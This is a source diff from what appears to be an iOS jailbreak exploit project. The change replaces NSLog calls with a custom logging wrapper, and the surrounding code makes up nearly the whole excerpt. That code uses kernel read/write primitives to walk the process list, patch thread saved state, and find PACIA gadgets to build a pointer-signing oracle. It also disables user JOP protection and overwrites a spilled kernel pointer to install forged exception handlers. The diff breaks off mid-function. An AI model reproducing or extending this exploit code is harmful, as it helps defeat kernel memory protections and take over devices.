@@ -21,6 +21,18 @@
 #import <sys/sysctl.h>
 #import <sys/time.h>
 
+#import <stdarg.h>
+
+extern void RCDemoLog(NSString *line);
+static void RCDemoLogF(NSString *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    if (line) RCDemoLog(line);
+}
+
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
 #endif
@@ -69,7 +81,7 @@ static mach_port_t rc_create_exception_port(void)
     mach_port_t port = MACH_PORT_NULL;
     kern_return_t kr = mach_port_construct(mach_task_self(), &options, 0, &port);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] mach_port_construct failed kr=%#x (%s)", kr,
+        RCDemoLogF(@"[rc] mach_port_construct failed kr=%#x (%s)", kr,
               mach_error_string(kr));
         return MACH_PORT_NULL;
     }
@@ -95,14 +107,14 @@ static void rc_reply_with_state(rc_exception_message *exc,
                                 RC_EXCEPTION_REPLY_SIZE, 0, MACH_PORT_NULL,
                                 MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] exception reply failed kr=%#x (%s)", kr,
+        RCDemoLogF(@"[rc] exception reply failed kr=%#x (%s)", kr,
               mach_error_string(kr));
     }
 }
 
 int frankiesl0p_rc_exctest(void)
 {
-    NSLog(@"[rc] exctest start");
+    RCDemoLogF(@"[rc] exctest start");
 
     mach_port_t exPort = rc_create_exception_port();
     if (!exPort) return -1;
@@ -110,7 +122,7 @@ int frankiesl0p_rc_exctest(void)
     mach_port_t thread = MACH_PORT_NULL;
     kern_return_t kr = thread_create(mach_task_self(), &thread);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] thread_create failed kr=%#x (%s)", kr,
+        RCDemoLogF(@"[rc] thread_create failed kr=%#x (%s)", kr,
               mach_error_string(kr));
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         return -1;
@@ -120,7 +132,7 @@ int frankiesl0p_rc_exctest(void)
         EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION, exPort,
         EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] thread_set_exception_ports failed kr=%#x (%s)", kr,
+        RCDemoLogF(@"[rc] thread_set_exception_ports failed kr=%#x (%s)", kr,
               mach_error_string(kr));
         thread_terminate(thread);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
@@ -132,7 +144,7 @@ int frankiesl0p_rc_exctest(void)
     uint64_t sp = (uint64_t)(uintptr_t)stack + 0x4000;
     void *getpidPtr = dlsym(RTLD_DEFAULT, "getpid");
     if (!getpidPtr) {
-        NSLog(@"[rc] getpid not found");
+        RCDemoLogF(@"[rc] getpid not found");
         thread_terminate(thread);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         return -1;
@@ -157,7 +169,7 @@ int frankiesl0p_rc_exctest(void)
 
     kr = thread_set_state(thread, ARM_THREAD_STATE64,
                           (thread_state_t)&state, ARM_THREAD_STATE64_COUNT);
-    NSLog(@"[rc] thread_set_state kr=%#x (%s)", kr, mach_error_string(kr));
+    RCDemoLogF(@"[rc] thread_set_state kr=%#x (%s)", kr, mach_error_string(kr));
     if (kr != KERN_SUCCESS) {
         thread_terminate(thread);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
@@ -165,13 +177,13 @@ int frankiesl0p_rc_exctest(void)
     }
 
     kr = thread_resume(thread);
-    NSLog(@"[rc] thread_resume kr=%#x (%s)", kr, mach_error_string(kr));
+    RCDemoLogF(@"[rc] thread_resume kr=%#x (%s)", kr, mach_error_string(kr));
 
     rc_exception_message exc;
     memset(&exc, 0, sizeof(exc));
     kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
                   RC_EXCEPTION_MSG_SIZE, exPort, 5000, MACH_PORT_NULL);
-    NSLog(@"[rc] mach_msg kr=%#x (%s) size=%u id=%#x exception=%#x "
+    RCDemoLogF(@"[rc] mach_msg kr=%#x (%s) size=%u id=%#x exception=%#x "
           "codeCnt=%u pc=%#llx lr=%#llx sp=%#llx x0=%#llx flags=%#x",
           kr, mach_error_string(kr), exc.Head.msgh_size, exc.Head.msgh_id,
           exc.exception, exc.codeCnt, exc.threadState.__pc,
@@ -182,17 +194,17 @@ int frankiesl0p_rc_exctest(void)
     if (kr == KERN_SUCCESS) {
         uint64_t ret = exc.threadState.__x[0];
         ok = (ret == (uint64_t)getpid());
-        NSLog(@"[rc] captured return=%#llx expected=%#llx -> %s", ret,
+        RCDemoLogF(@"[rc] captured return=%#llx expected=%#llx -> %s", ret,
               (uint64_t)getpid(), ok ? "PASS" : "MISMATCH");
         rc_reply_with_state(&exc, &exc.threadState);
     } else {
-        NSLog(@"[rc] exception receive failed");
+        RCDemoLogF(@"[rc] exception receive failed");
     }
 
     thread_terminate(thread);
     mach_port_destruct(mach_task_self(), exPort, 0, 0);
     free(stack);
-    NSLog(@"[rc] exctest done ok=%d", ok);
+    RCDemoLogF(@"[rc] exctest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -261,7 +273,7 @@ static uint64_t rc_find_pacia_gadget(void)
                     if (k == rd) movThenRet = NO;
                 }
                 if (!direct && !movThenRet) continue;
-                NSLog(@"[rc] pacia gadget in %s at %#llx rd=x%u rn=x%u %s",
+                RCDemoLogF(@"[rc] pacia gadget in %s at %#llx rd=x%u rn=x%u %s",
                       _dyld_get_image_name(i), (uint64_t)(uintptr_t)(data + o),
                       rd, rn, direct ? "ret" : "mov-ret");
                 g_rcPaciaRd = rd;
@@ -290,7 +302,7 @@ static int rc_run_gadget(mach_port_t thr, uint64_t gadget, uint64_t ptr,
         EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION, exPort,
         EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] set exc ports kr=%#x", kr);
+        RCDemoLogF(@"[rc] set exc ports kr=%#x", kr);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         return -1;
     }
@@ -309,7 +321,7 @@ static int rc_run_gadget(mach_port_t thr, uint64_t gadget, uint64_t ptr,
                           ARM_THREAD_STATE64_COUNT);
     if (kr == KERN_SUCCESS) kr = thread_resume(thr);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] gadget bootstrap kr=%#x", kr);
+        RCDemoLogF(@"[rc] gadget bootstrap kr=%#x", kr);
         thread_terminate(thr);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         free(stack);
@@ -353,7 +365,7 @@ static mach_port_t rc_new_thread(uint64_t task, uint64_t *baseOut)
         if (!seen) found = after[i];
     }
     if (!found) {
-        NSLog(@"[rc] new thread base not found (before=%d after=%d)",
+        RCDemoLogF(@"[rc] new thread base not found (before=%d after=%d)",
               nBefore, nAfter);
     }
     *baseOut = found;
@@ -362,23 +374,23 @@ static mach_port_t rc_new_thread(uint64_t task, uint64_t *baseOut)
 
 int frankiesl0p_rc_oracletest(void)
 {
-    NSLog(@"[rc] oracletest start");
+    RCDemoLogF(@"[rc] oracletest start");
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     uint64_t task = proc_self() + ksizeof(proc);
     uint64_t gadget = rc_find_pacia_gadget();
-    NSLog(@"[rc] gadget=%#llx rd=x%u rn=x%u cap=x%u task=%#llx", gadget,
+    RCDemoLogF(@"[rc] gadget=%#llx rd=x%u rn=x%u cap=x%u task=%#llx", gadget,
           g_rcPaciaRd, g_rcPaciaRn, g_rcPaciaCap, task);
     if (!gadget) return -1;
 
     uint64_t ptr = 0x1122334455ULL, mod = 0x6789;
     uint64_t baseA = 0;
     mach_port_t thrA = rc_new_thread(task, &baseA);
-    NSLog(@"[rc] thread A port=%#x base=%#llx", thrA, baseA);
+    RCDemoLogF(@"[rc] thread A port=%#x base=%#llx", thrA, baseA);
     if (!thrA || !baseA) return -1;
     uint64_t sigA = 0;
     int rA = rc_run_gadget(thrA, gadget, ptr, mod, &sigA);
-    NSLog(@"[rc] thread A sig=%#llx rc=%d", sigA, rA);
+    RCDemoLogF(@"[rc] thread A sig=%#llx rc=%d", sigA, rA);
 
     static const uint32_t kCandidates[] = {
         0x1b8, 0x1c0, 0x1c8, 0x1a0, 0x1a8, 0x1b0, 0x1d0, 0x1d8,
@@ -391,7 +403,7 @@ int frankiesl0p_rc_oracletest(void)
         uint32_t off = kCandidates[ci];
         sourcePairs[ci][0] = kread64(baseA + off);
         sourcePairs[ci][1] = kread64(baseA + off + 8);
-        NSLog(@"[rc] A[%#x]=%016llx,%016llx", off, sourcePairs[ci][0],
+        RCDemoLogF(@"[rc] A[%#x]=%016llx,%016llx", off, sourcePairs[ci][0],
               sourcePairs[ci][1]);
     }
     int passCount = 0;
@@ -406,7 +418,7 @@ int frankiesl0p_rc_oracletest(void)
         uint64_t sigB = 0;
         int rB = rc_run_gadget(thrB, gadget, ptr, mod, &sigB);
         BOOL pass = (rB == 0 && sigB == sigA);
-        NSLog(@"[rc] cand %#x src=%016llx,%016llx sigB=%#llx rc=%d %s",
+        RCDemoLogF(@"[rc] cand %#x src=%016llx,%016llx sigB=%#llx rc=%d %s",
               off, src[0], src[1], sigB, rB, pass ? "PASS" : "no");
         if (pass) passCount++;
         // Best-effort restore of the candidate fields.
@@ -434,12 +446,12 @@ int frankiesl0p_rc_oracletest(void)
             uint64_t sigB = 0;
             int rB = copyOK ? rc_run_gadget(thrB, gadget, ptr, mod, &sigB) : -1;
             BOOL pass = (rB == 0 && sigB == sigA);
-            NSLog(@"[rc] machine-area copy copyOK=%d sigB=%#llx %s", copyOK,
+            RCDemoLogF(@"[rc] machine-area copy copyOK=%d sigB=%#llx %s", copyOK,
                   sigB, pass ? "PASS" : "no");
             if (pass) passCount++;
         }
     }
-    NSLog(@"[rc] oracletest done passes=%d", passCount);
+    RCDemoLogF(@"[rc] oracletest done passes=%d", passCount);
     return passCount ? 0 : -1;
 }
 
@@ -474,7 +486,7 @@ static uint64_t rc_saved_state_ptr(uint64_t threadBase)
 
 int frankiesl0p_rc_statetest(void)
 {
-    NSLog(@"[rc] statetest start");
+    RCDemoLogF(@"[rc] statetest start");
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     uint64_t task = proc_self() + ksizeof(proc);
@@ -488,7 +500,7 @@ int frankiesl0p_rc_statetest(void)
 
     uint64_t base = 0;
     mach_port_t thr = rc_new_thread(task, &base);
-    NSLog(@"[rc] state thread port=%#x base=%#llx", thr, base);
+    RCDemoLogF(@"[rc] state thread port=%#x base=%#llx", thr, base);
     if (!thr || !base) return -1;
 
     thread_set_exception_ports(thr, EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION,
@@ -499,7 +511,7 @@ int frankiesl0p_rc_statetest(void)
     if (!stack || !msgBuf) return -1;
     memset(stack, 0, 0x8000);
     void *machMsgTrap = dlsym(RTLD_DEFAULT, "mach_msg_trap");
-    NSLog(@"[rc] mach_msg_trap=%p", machMsgTrap);
+    RCDemoLogF(@"[rc] mach_msg_trap=%p", machMsgTrap);
     if (!machMsgTrap) return -1;
 
     rc_thread_state64 st;
@@ -517,7 +529,7 @@ int frankiesl0p_rc_statetest(void)
     kern_return_t kr = thread_set_state(thr, ARM_THREAD_STATE64,
         (thread_state_t)&st, ARM_THREAD_STATE64_COUNT);
     if (kr == KERN_SUCCESS) kr = thread_resume(thr);
-    NSLog(@"[rc] blocked thread bootstrap kr=%#x (%s)", kr,
+    RCDemoLogF(@"[rc] blocked thread bootstrap kr=%#x (%s)", kr,
           mach_error_string(kr));
 
     usleep(150000);
@@ -525,13 +537,13 @@ int frankiesl0p_rc_statetest(void)
     uint64_t pc = statePtr ? kread64(statePtr + RC_OFF_STATE_PC) : 0;
     uint64_t lr = statePtr ? kread64(statePtr + RC_OFF_STATE_LR) : 0;
     uint64_t sp = statePtr ? kread64(statePtr + RC_OFF_STATE_SP) : 0;
-    NSLog(@"[rc] state ptr=%#llx pc=%#llx lr=%#llx sp=%#llx", statePtr, pc, lr, sp);
+    RCDemoLogF(@"[rc] state ptr=%#llx pc=%#llx lr=%#llx sp=%#llx", statePtr, pc, lr, sp);
 
     int ok = 0;
     if (statePtr && (pc >> 40) == 0 && pc != 0) {
         uint64_t badPc = 0x1;
         int w = krw_kwritebuf(statePtr + RC_OFF_STATE_PC, &badPc, 8);
-        NSLog(@"[rc] state PC patch w=%d", w);
+        RCDemoLogF(@"[rc] state PC patch w=%d", w);
         // Wake the blocked receive.
         uint8_t sendBuf[0x18] = {0};
         mach_msg_header_t *hdr = (mach_msg_header_t *)sendBuf;
@@ -542,20 +554,20 @@ int frankiesl0p_rc_statetest(void)
         hdr->msgh_id = 0x1234;
         kr = mach_msg(hdr, MACH_SEND_MSG, 0x18, 0, MACH_PORT_NULL,
                       MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
-        NSLog(@"[rc] wake send kr=%#x (%s)", kr, mach_error_string(kr));
+        RCDemoLogF(@"[rc] wake send kr=%#x (%s)", kr, mach_error_string(kr));
 
         rc_exception_message exc;
         memset(&exc, 0, sizeof(exc));
         kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
                       RC_EXCEPTION_MSG_SIZE, exPort, 5000, MACH_PORT_NULL);
         if (kr == KERN_SUCCESS) {
-            NSLog(@"[rc] fault state exception=%#x pc=%#llx lr=%#llx x0=%#llx",
+            RCDemoLogF(@"[rc] fault state exception=%#x pc=%#llx lr=%#llx x0=%#llx",
                   exc.exception, exc.threadState.__pc, exc.threadState.__lr,
                   exc.threadState.__x[0]);
             ok = (exc.threadState.__pc == 0x1);
             rc_reply_with_state(&exc, &exc.threadState);
         } else {
-            NSLog(@"[rc] no fault exception kr=%#x (%s)", kr,
+            RCDemoLogF(@"[rc] no fault exception kr=%#x (%s)", kr,
                   mach_error_string(kr));
         }
     }
@@ -565,7 +577,7 @@ int frankiesl0p_rc_statetest(void)
     mach_port_destruct(mach_task_self(), rcvPort, 0, 0);
     free(stack);
     free(msgBuf);
-    NSLog(@"[rc] statetest done ok=%d", ok);
+    RCDemoLogF(@"[rc] statetest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -723,14 +735,14 @@ static BOOL rc_target_disable_user_jop(uint64_t thread)
     if (!rc_kptr_ok(thread)) return NO;
     uint64_t q = 0;
     if (!rc_read_safe(thread + RC_THREAD_MACHINE_FLAGS, &q, 8)) {
-        NSLog(@"[rc] jop: flags read failed thread=%#llx", thread);
+        RCDemoLogF(@"[rc] jop: flags read failed thread=%#llx", thread);
         return NO;
     }
     uint32_t flags = (uint32_t)q;
     uint32_t pad = (uint32_t)(q >> 32);
-    NSLog(@"[rc] jop: thread=%#llx flags=%#x pad=%#x", thread, flags, pad);
+    RCDemoLogF(@"[rc] jop: thread=%#llx flags=%#x pad=%#x", thread, flags, pad);
     if (flags & RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP) {
-        NSLog(@"[rc] jop: already disabled");
+        RCDemoLogF(@"[rc] jop: already disabled");
         return YES;
     }
     uint64_t desired = (1ULL << 32) |
@@ -741,7 +753,7 @@ static BOOL rc_target_disable_user_jop(uint64_t thread)
     uint32_t flags2 = (uint32_t)q2;
     BOOL ok = (r == 0) && readOK &&
         (flags2 & RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP);
-    NSLog(@"[rc] jop: kmax r=%d flags_now=%#x pad_now=%#x ok=%d", r, flags2,
+    RCDemoLogF(@"[rc] jop: kmax r=%d flags_now=%#x pad_now=%#x ok=%d", r, flags2,
           readOK ? (uint32_t)(q2 >> 32) : 0, ok);
     return ok;
 }
@@ -766,7 +778,7 @@ static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
     if (!rc_kptr_ok(thread)) return NO;
     uint64_t q = 0;
     if (!rc_read_safe(thread + RC_THREAD_OPTIONS, &q, 8)) {
-        NSLog(@"[rc] tss: options read failed thread=%#llx", thread);
+        RCDemoLogF(@"[rc] tss: options read failed thread=%#llx", thread);
         return NO;
     }
     if (!(q & RC_TH_IN_MACH_EXCEPTION)) return YES;
@@ -775,7 +787,7 @@ static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
     uint64_t q1 = 0;
     BOOL read1 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q1, 8);
     if (r0 != 0 || !read1 || (q1 & RC_TH_IN_MACH_EXCEPTION)) {
-        NSLog(@"[rc] tss: exact zero failed q=%#llx r=%d now=%#llx", q, r0, q1);
+        RCDemoLogF(@"[rc] tss: exact zero failed q=%#llx r=%d now=%#llx", q, r0, q1);
         return NO;
     }
     int r1 = krw_kmax64(thread + RC_THREAD_OPTIONS,
@@ -783,7 +795,7 @@ static BOOL rc_target_clear_in_mach_exception(uint64_t thread)
     uint64_t q2 = 0;
     BOOL read2 = rc_read_safe(thread + RC_THREAD_OPTIONS, &q2, 8);
     BOOL ok = read2 && !(q2 & RC_TH_IN_MACH_EXCEPTION);
-    NSLog(@"[rc] tss: options %#llx zero r=%d -> %#llx max r=%d -> %#llx "
+    RCDemoLogF(@"[rc] tss: options %#llx zero r=%d -> %#llx max r=%d -> %#llx "
           "want=%#llx ok=%d", q, r0, q1, r1, q2, desiredOptions, ok);
     return ok;
 }
@@ -850,14 +862,14 @@ static uint64_t rc_proc_by_name_once(const char *name)
 {
     uint64_t allproc = ksymbol(allproc);
     if (!allproc) {
-        NSLog(@"[rc] proc: allproc symbol missing");
+        RCDemoLogF(@"[rc] proc: allproc symbol missing");
         return 0;
     }
     static BOOL loggedAllproc;
     if (!loggedAllproc) {
         loggedAllproc = YES;
         uint64_t slide = gSystemInfo.kernelConstant.slide;
-        NSLog(@"[rc] allproc=%#llx slide=%#llx static_allproc=%#llx",
+        RCDemoLogF(@"[rc] allproc=%#llx slide=%#llx static_allproc=%#llx",
               allproc, slide, allproc - slide);
     }
     uint64_t cur = kread_ptr(allproc);
@@ -879,7 +891,7 @@ static uint64_t rc_proc_by_name_once(const char *name)
         if (!next || next == cur || next == allproc) break;
         cur = next;
         if ((i & 0x7f) == 0x7f) {
-            NSLog(@"[rc] proc: walk %d cur=%#llx", i + 1, cur);
+            RCDemoLogF(@"[rc] proc: walk %d cur=%#llx", i + 1, cur);
         }
     }
     return 0;
@@ -891,7 +903,7 @@ static uint64_t rc_proc_by_name(const char *name)
         uint64_t proc = rc_proc_by_name_once(name);
         if (proc) return proc;
         if (attempt < 2) {
-            NSLog(@"[rc] proc: %s walk incomplete, retry %d", name, attempt + 1);
+            RCDemoLogF(@"[rc] proc: %s walk incomplete, retry %d", name, attempt + 1);
             sleep(1);
         }
     }
@@ -934,7 +946,7 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
         usleep(25000);
     }
     uint64_t unp = rc_unpac_ptr(rawv);
-    NSLog(@"[rc] install: kstackptr raw=%#llx unp=%#llx off=%#x", rawv, unp,
+    RCDemoLogF(@"[rc] install: kstackptr raw=%#llx unp=%#llx off=%#x", rawv, unp,
           (uint32_t)(unp & 0x3fff));
     if (!unp || (unp & 7)) return 0;
     uint64_t top = unp >> 32;
@@ -967,14 +979,14 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack)
     uint64_t sp = rc64_safe(kstack + 0x60);
     uint64_t slide = gSystemInfo.kernelConstant.slide;
     uint64_t wantLr = RC_LR_AFTER_MTX_LOCK + slide;
-    NSLog(@"[rc] install: saved fp=%#llx sp=%#llx slide=%#llx wantLr=%#llx",
+    RCDemoLogF(@"[rc] install: saved fp=%#llx sp=%#llx slide=%#llx wantLr=%#llx",
           fp, sp, slide, wantLr);
     for (int i = 0; i < 20; i++) {
         if (!rc_kptr_ok(fp) || fp <= sp || fp >= kstack) break;
         uint64_t lr = rc_unpac_ptr(rc64_safe(fp + 8));
         uint64_t prev = rc_unpac_ptr(rc64_safe(fp));
         if (!(i & 3) || lr == wantLr) {
-            NSLog(@"[rc] install: frame %d fp=%#llx lr=%#llx", i, fp, lr);
+            RCDemoLogF(@"[rc] install: frame %d fp=%#llx lr=%#llx", i, fp, lr);
         }
         if (lr == wantLr) {
             return fp + RC_MTX_X27_SPILL_FROM_FP;
@@ -986,26 +998,26 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack)
 
 static BOOL rc_patch_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro)
 {
-    NSLog(@"[rc] install: patch slot=%#llx old=%#llx new=%#llx", slot, dummyTro,
+    RCDemoLogF(@"[rc] install: patch slot=%#llx old=%#llx new=%#llx", slot, dummyTro,
           targetTro);
     // Canary: max(slot, dummyTro-1) stores the needle back unchanged, so a
     // successful carrier load proves a stack address is accepted without
     // altering the blocked thread's state.
     int c = krw_kmax64(slot, dummyTro - 1);
-    NSLog(@"[rc] install: x27 canary r=%d", c);
+    RCDemoLogF(@"[rc] install: x27 canary r=%d", c);
     if (c != 0) return NO;
     if (targetTro > dummyTro) {
         int r = krw_kmax64(slot, targetTro);
-        NSLog(@"[rc] install: x27 max r=%d", r);
+        RCDemoLogF(@"[rc] install: x27 max r=%d", r);
         return r == 0;
     }
     int r = krw_kwrite64_exact(slot, targetTro);
-    NSLog(@"[rc] install: x27 exact r=%d", r);
+    RCDemoLogF(@"[rc] install: x27 exact r=%d", r);
     if (r != 0) {
         // The composed route clears the target first; put the needle back so
         // a released thread never resumes with a null tro.
         int rr = krw_kmax64(slot, dummyTro);
-        NSLog(@"[rc] install: x27 restore r=%d", rr);
+        RCDemoLogF(@"[rc] install: x27 restore r=%d", rr);
         return NO;
     }
     return YES;
@@ -1045,7 +1057,7 @@ static int rc_find_actions_off(uint64_t tro, uint64_t wantPort)
                                : (port != 0 && rc_kptr_ok(port));
         if (flavor == ARM_THREAD_STATE64 && behavior == RC_EXC_BEHAVIOR &&
             portOk) {
-            NSLog(@"[rc] verify: actions field at tro+%#llx arr=%#llx "
+            RCDemoLogF(@"[rc] verify: actions field at tro+%#llx arr=%#llx "
                   "port=%#llx", off, arr, port);
             return (int)off;
         }
@@ -1056,12 +1068,12 @@ static int rc_find_actions_off(uint64_t tro, uint64_t wantPort)
 static void rc_dump_tro(const char *tag, uint64_t tro)
 {
     if (!rc_kptr_ok(tro)) {
-        NSLog(@"[rc] dump %s: bad tro %#llx", tag, tro);
+        RCDemoLogF(@"[rc] dump %s: bad tro %#llx", tag, tro);
         return;
     }
     uint64_t q[12];
     for (int i = 0; i < 12; i++) q[i] = rc64_safe(tro + 0x30 + 8 * i);
-    NSLog(@"[rc] dump %s tro=%#llx +30: %#llx %#llx %#llx %#llx %#llx %#llx "
+    RCDemoLogF(@"[rc] dump %s tro=%#llx +30: %#llx %#llx %#llx %#llx %#llx %#llx "
           "%#llx %#llx %#llx %#llx %#llx %#llx", tag, tro, q[0], q[1], q[2],
           q[3], q[4], q[5], q[6], q[7], q[8], q[9], q[10], q[11]);
 }
@@ -1071,7 +1083,7 @@ static BOOL rc_verify_actions(uint64_t tro, mach_port_t exPort)
     uint64_t want = task_get_ipc_port_object(task_self(), exPort);
     int off = rc_find_actions_off(tro, want);
     if (off < 0) {
-        NSLog(@"[rc] verify: no actions field found in tro %#llx (want=%#llx)",
+        RCDemoLogF(@"[rc] verify: no actions field found in tro %#llx (want=%#llx)",
               tro, want);
         return NO;
     }
@@ -1082,11 +1094,11 @@ static BOOL rc_verify_actions(uint64_t tro, mach_port_t exPort)
         uint32_t flavor = 0, behavior = 0;
         if (!rc_action_read_at(tro, (uint64_t)off, ty, &port, &flavor,
                                &behavior)) {
-            NSLog(@"[rc] verify: type %d unreadable", ty);
+            RCDemoLogF(@"[rc] verify: type %d unreadable", ty);
             all = NO;
             continue;
         }
-        NSLog(@"[rc] verify: type=%d port=%#llx want=%#llx flavor=%u "
+        RCDemoLogF(@"[rc] verify: type=%d port=%#llx want=%#llx flavor=%u "
               "behavior=%#x", ty, port, want, flavor, behavior);
         BOOL portOk = want ? (port == want) : (port != 0 && rc_kptr_ok(port));
         if (!portOk || flavor != ARM_THREAD_STATE64 ||
@@ -1118,7 +1130,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
                                mach_port_t exPort)
 {
     if (g_rcSessionUnsafe) {
-        NSLog(@"[rc] install: refusing, previous session left unsafe state");
+        RCDemoLogF(@"[rc] install: refusing, previous session left unsafe state");
         return NO;
     }
     uint64_t task = task_self();
@@ -1134,7 +1146,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     mach_port_t dummyPort = pthread_mach_thread_np(dummyPt);
     uint64_t dummyThread = rc_thread_by_port(dummyPort);
     if (!dummyThread) {
-        NSLog(@"[rc] install: cannot resolve dummy thread");
+        RCDemoLogF(@"[rc] install: cannot resolve dummy thread");
         return NO;
     }
     uint64_t dummyTro = rc64_fast(dummyThread + RC_THREAD_T_TRO);
@@ -1145,7 +1157,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         uint64_t dnq = dq | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
         int tr = krw_kmax64(dummyThread + RC_THREAD_AST - 4, dnq);
         uint64_t db = rc64_safe(dummyThread + RC_THREAD_AST - 4);
-        NSLog(@"[rc] astcarrier: q=%#llx r=%d back=%#llx", dq, tr, db);
+        RCDemoLogF(@"[rc] astcarrier: q=%#llx r=%d back=%#llx", dq, tr, db);
     }
     // The fake owner is this installer thread (upstream's g_RC_selfThreadCtid):
     // lck_mtx_lock only parks the contended thread on the mutex turnstile when
@@ -1157,12 +1169,12 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     uint64_t mutexQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
     uint32_t mutexData = (uint32_t)mutexQword;
     uint32_t mutexTail = (uint32_t)(mutexQword >> 32);
-    NSLog(@"[rc] install: dummy=%#llx tro=%#llx self=%#llx ctid=%u "
+    RCDemoLogF(@"[rc] install: dummy=%#llx tro=%#llx self=%#llx ctid=%u "
           "mutex=%#x tail=%#x", dummyThread, dummyTro, selfThread, ownerCtid,
           mutexData, mutexTail);
     if (!dummyTro || !ownerCtid || ownerCtid >= RC_LOCK_RELEASE ||
         mutexData != 0 || mutexTail != 0) {
-        NSLog(@"[rc] install: dummy state not usable");
+        RCDemoLogF(@"[rc] install: dummy state not usable");
         return NO;
     }
 
@@ -1175,17 +1187,17 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     mach_port_t callPort = pthread_mach_thread_np(callPt);
     uint64_t callThread = rc_thread_by_port(callPort);
     if (!callThread) {
-        NSLog(@"[rc] install: cannot resolve call thread");
+        RCDemoLogF(@"[rc] install: cannot resolve call thread");
         return NO;
     }
-    NSLog(@"[rc] install: call thread=%#llx (stack read post-block)",
+    RCDemoLogF(@"[rc] install: call thread=%#llx (stack read post-block)",
           callThread);
     usleep(250000);
 
     // --- arm the block: dummy mutex looks owned by our live thread ---------
     int mr = krw_kmax64(dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
     uint32_t mutexNow = rc32_safe(dummyThread + RC_THREAD_MUTEX_DATA);
-    NSLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
+    RCDemoLogF(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
     if (mr != 0 || mutexNow != ownerCtid) return NO;
 
     // --- bootstrap the syscall thread through the exception-reply path -----
@@ -1196,7 +1208,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     kern_return_t resKr = thread_resume(callPort);
     rc_exception_message bootExc;
     BOOL gotFault = callMon && rc_wait_exception(callMon, &bootExc, 5000);
-    NSLog(@"[rc] install: bootstrap set=%#x resume=%#x fault=%d pc=%#llx "
+    RCDemoLogF(@"[rc] install: bootstrap set=%#x resume=%#x fault=%d pc=%#llx "
           "sp=%#llx", setKr, resKr, gotFault,
           gotFault ? bootExc.threadState.__pc : 0,
           gotFault ? bootExc.threadState.__sp : 0);
@@ -1222,7 +1234,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     usleep(150000);
     rc_exception_message early;
     BOOL earlyFault = callMon && rc_wait_exception(callMon, &early, 400);
-    NSLog(@"[rc] install: post-reply fault=%d pc=%#llx lr=%#llx", earlyFault,
+    RCDemoLogF(@"[rc] install: post-reply fault=%d pc=%#llx lr=%#llx", earlyFault,
           earlyFault ? early.threadState.__pc : 0,
           earlyFault ? early.threadState.__lr : 0);
 
@@ -1244,7 +1256,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         if (!slot) slot = rc_find_spilled_tro(ks);
         uint64_t reg = rc64_safe(ks + 0x40);
         uint64_t spilled = slot ? rc64_safe(slot) : 0;
-        NSLog(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
+        RCDemoLogF(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
               "spill=%#llx", i, ks, reg, slot, spilled);
         if (spilled == dummyTro) {
             needle = YES;
@@ -1256,11 +1268,11 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     BOOL patched = NO;
     if (needle) {
         patched = rc_patch_slot(slot, dummyTro, targetTro);
-        NSLog(@"[rc] install: slot after patch=%#llx", rc64_safe(slot));
+        RCDemoLogF(@"[rc] install: slot after patch=%#llx", rc64_safe(slot));
     } else {
-        NSLog(@"[rc] install: needle not on stack, skipping patch");
+        RCDemoLogF(@"[rc] install: needle not on stack, skipping patch");
     }
-    NSLog(@"[rc] install: patched=%d", patched);
